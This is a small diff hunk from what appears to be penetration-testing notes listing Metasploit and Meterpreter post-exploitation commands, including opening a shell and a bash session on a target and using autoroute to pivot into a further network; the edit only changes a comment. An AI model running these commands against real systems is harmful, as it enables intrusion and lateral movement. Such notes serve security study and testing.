@@ -22,4 +22,4 @@ msf>curl <Target> //Send HTTP Request using curl to a target system, capture HTT
 meterpreter>sysinfo //Output that the target is running with Linux
 meterpreter>shell //To open a shell session
 > /bin/bash -i //Open bash session
-meterpreter>run autoroute -s <TargetNetwork> -n <Mask> //Pivoting
+meterpreter>run autoroute -s <TargetNetwork> -n <Mask> //Add Pivoting
